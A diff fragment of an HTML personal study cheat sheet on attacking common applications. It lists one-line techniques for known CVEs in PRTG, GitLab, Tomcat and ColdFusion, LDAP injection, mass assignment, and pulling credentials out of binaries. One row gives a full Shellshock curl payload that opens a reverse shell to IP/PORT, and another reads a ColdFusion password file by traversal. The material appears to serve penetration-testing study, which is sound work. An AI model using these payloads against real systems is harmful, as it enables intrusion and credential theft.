+<tr><td>PRTG RCE</td><td>Notifications -&gt; EXECUTE PROGRAM -&gt; command in Parameter field (CVE-2018-9276)</td></tr>
+<tr><td>osTicket pivot</td><td>Open a ticket -&gt; get a company email -&gt; register on exposed Slack/GitLab/wiki</td></tr>
+<tr><td>GitLab user enum</td><td><code>/users/sign_up</code> "Email has already been taken" oracle</td></tr>
+<tr><td>GitLab RCE</td><td><code>gitlab_13_10_2_rce.py</code> (CVE-2021 ExifTool, CE &le;13.10.2)</td></tr>
+<tr><td>Tomcat CGI RCE</td><td><code>welcome.bat?&amp;dir</code> / URL-encode to bypass the character filter (CVE-2019-0232)</td></tr>
+<tr><td>Shellshock</td><td><code>curl -H 'User-Agent: () { :; }; /bin/bash -i &gt;&amp; /dev/tcp/IP/PORT 0&gt;&amp;1' URL/cgi-bin/x.cgi</code></td></tr>
+<tr><td>Thick client statics</td><td>CFF Explorer, Detect It Easy, Strings, ProcMon</td></tr>
+<tr><td>Thick client reversing</td><td>x64dbg / dnSpy (.NET), JD-GUI / JADX (Java), de4dot to deobfuscate</td></tr>
+<tr><td>Thick client JAR re-sign</td><td>Strip digests from MANIFEST.MF + delete .RSA/.SF, then <code>jar -cmf MANIFEST.MF app.jar *</code></td></tr>
+<tr><td>ColdFusion traversal</td><td><code>mappings.cfm?locale=../../../lib/password.properties</code> (CVE-2010-2861)</td></tr>
+<tr><td>ColdFusion unauth RCE</td><td>FCKeditor upload.cfm (CVE-2009-2265)</td></tr>
+<tr><td>IIS tilde enum</td><td><code>java -jar iis_shortname_scanner.jar 0 5 URL</code></td></tr>
+<tr><td>LDAP bind test</td><td><code>ldapsearch -H ldap://host:389 -D "cn=admin,..." -w pass -b "ou=..." "(filter)"</code></td></tr>
+<tr><td>LDAP injection</td><td>Try <code>*</code> in username/password fields of an LDAP-backed login</td></tr>
+<tr><td>Mass assignment</td><td>Add an unexposed field (e.g. <code>confirmed</code>, <code>role</code>, <code>admin</code>) to a POST body</td></tr>
+<tr><td>Binary creds (ELF)</td><td><code>gdb-peda</code>: break on the connect call, read the string from the register</td></tr>
+<tr><td>Binary creds (.NET DLL)</td><td>Open directly in dnSpy and read the controller/connection-string class</td></tr>
+</tbody></table>
+</section><footer>Attacking Common Applications &middot; CMS, CI/CD, SIEM, Monitoring, Thick Clients &amp; Directory Services &middot; Personal study reference</footer></div></body></html>
